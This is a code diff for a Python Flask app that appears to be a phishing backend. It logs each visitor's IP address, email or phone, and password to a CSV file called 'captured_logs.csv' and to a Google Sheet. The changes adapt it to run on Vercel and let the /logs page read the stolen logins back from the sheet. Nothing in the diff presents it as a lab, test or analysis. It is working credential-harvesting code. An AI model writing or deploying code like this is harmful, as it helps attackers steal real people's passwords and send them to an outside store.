@@ -12,6 +12,9 @@ LOG_FILE = 'captured_logs.csv'
 SPREADSHEET_ID = '1-UIYxkz173dslGNWmk9CMbm3Fql9RHHwkWlGpITT8bs'
 CREDENTIALS_FILE = os.path.join(os.path.dirname(__file__), 'credentials.json')
 
+# Detect if running on Vercel (read-only filesystem)
+IS_VERCEL = os.environ.get('VERCEL', False)
+
 # ===== Google Sheets Setup =====
 SCOPES = [
     'https://www.googleapis.com/auth/spreadsheets',
@@ -42,20 +45,24 @@ def get_google_sheet():
 
 # ===== Initialize local CSV log =====
 def init_log_file():
-    if not os.path.exists(LOG_FILE):
+    if not IS_VERCEL and not os.path.exists(LOG_FILE):
         with open(LOG_FILE, 'w', newline='', encoding='utf-8') as f:
             writer = csv.writer(f)
             writer.writerow(['DATE & TIME', 'IP ADDRESS', 'EMAIL / PHONE', 'PASSWORD'])
 
 
-# ===== Log entry to both CSV and Google Sheets =====
+# ===== Log entry to CSV (local) and Google Sheets =====
 def log_entry(ip, email, password):
     timestamp = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
 
-    # 1. Save to local CSV
-    with open(LOG_FILE, 'a', newline='', encoding='utf-8') as f:
-        writer = csv.writer(f)
-        writer.writerow([timestamp, ip, email, password])
+    # 1. Save to local CSV (skip on Vercel — read-only filesystem)
+    if not IS_VERCEL:
+        try:
+            with open(LOG_FILE, 'a', newline='', encoding='utf-8') as f:
+                writer = csv.writer(f)
+                writer.writerow([timestamp, ip, email, password])
+        except OSError:
+            pass
 
     # 2. Save to Google Sheets
     try:
@@ -98,12 +105,22 @@ def submit():
 
 @app.route('/logs')
 def view_logs():
-    if not os.path.exists(LOG_FILE):
-        return '<h3>No logs captured yet.</h3>'
+    # On Vercel, read from Google Sheets instead of CSV
+    rows = []
 
-    with open(LOG_FILE, 'r', encoding='utf-8') as f:
-        reader = csv.reader(f)
-        rows = list(reader)
+    if IS_VERCEL:
+        try:
+            sheet = get_google_sheet()
+            if sheet:
+                rows = sheet.get_all_values()
+        except Exception as e:
+            return f'<h3>Error reading logs: {e}</h3>'
+    else:
+        if not os.path.exists(LOG_FILE):
+            return '<h3>No logs captured yet.</h3>'
+        with open(LOG_FILE, 'r', encoding='utf-8') as f:
+            reader = csv.reader(f)
+            rows = list(reader)
 
     if len(rows) <= 1:
         return '<h3>No logs captured yet.</h3>'
